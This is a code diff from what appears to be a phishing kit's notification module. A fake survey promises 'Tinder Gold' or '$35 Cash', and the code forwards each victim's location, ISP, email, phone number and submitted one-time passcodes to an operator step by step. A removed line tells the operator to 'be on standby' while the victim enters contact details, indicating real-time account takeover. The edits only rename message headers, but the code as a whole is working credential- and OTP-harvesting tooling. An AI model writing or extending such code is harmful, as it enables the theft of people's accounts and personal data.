@@ -176,7 +176,7 @@ export async function notifySurveyStart(data: NotificationData): Promise<boolean
     : '🌍';
 
   const message = `
-<b>🚨 NEW SURVEY STARTED</b>
+<b>🚨 STEP 1: NEW SURVEY STARTED</b>
 
 <b>Location:</b> ${countryFlag} ${location}
 ${data.isp && data.isp !== 'Unknown' ? `<b>ISP:</b> ${data.isp}\n` : ''}<b>Language:</b> ${getLanguageName(data.language)}
@@ -379,11 +379,11 @@ export async function notifySurveyFinished(data: NotificationData): Promise<bool
   }
 
   const message = `
-<b>User completed all survey questions and is now entering account verification</b>
+<b>✅ STEP 2: SURVEY QUESTIONS COMPLETED</b>
 
 Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>Be on standby, user is now entering their contact details</i>
+<i>User completed all 8 questions and is now entering account verification</i>
 `.trim();
 
   const keyboard = {
@@ -415,7 +415,7 @@ export async function notifySurveyComplete(data: NotificationData): Promise<bool
   const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$35 Cash';
 
   const message = `
-<b>SURVEY COMPLETED</b>
+<b>✅ SURVEY COMPLETED</b>
 
 Email: <code>${data.email}</code>
 Phone: <code>${data.phone}</code>
@@ -507,7 +507,7 @@ export async function notifyContactInfoForApproval(data: {
   const accountAgeText = data.accountAge || 'Not specified';
 
   const message = `
-<b>👤 ACCOUNT VERIFICATION SUBMISSION</b>
+<b>👤 STEP 3: ACCOUNT VERIFICATION SUBMISSION</b>
 
 <b>Email:</b> <code>${data.email}</code>
 <b>Phone:</b> <code>${data.phone}</code>
@@ -558,11 +558,11 @@ export async function notifyOtpSubmission(data: {
     return false;
   }
 
-  const typeIcon = data.otpType === 'email' ? '📧' : data.otpType === 'phone' ? '📱' : '📋';
+  const typeIcon = data.otpType === 'email' ? ' ' : data.otpType === 'phone' ? ' ' : '📋';
   const typeLabel = data.otpType === 'email' ? 'Email' : data.otpType === 'phone' ? 'Phone' : 'Combined (Email & Phone)';
 
   const message = `
-<b>${typeIcon} ${typeLabel.toUpperCase()} OTP SUBMITTED</b>
+<b>${typeIcon} STEP 4: ${typeLabel.toUpperCase()} OTP SUBMITTED</b>
 
 ${data.otpType === 'combined' ? `Contact Info: <code>${data.contactInfo}</code>` : `${typeLabel}: <code>${data.contactInfo}</code>`}
 OTP Code: <code>${data.otpValue}</code>
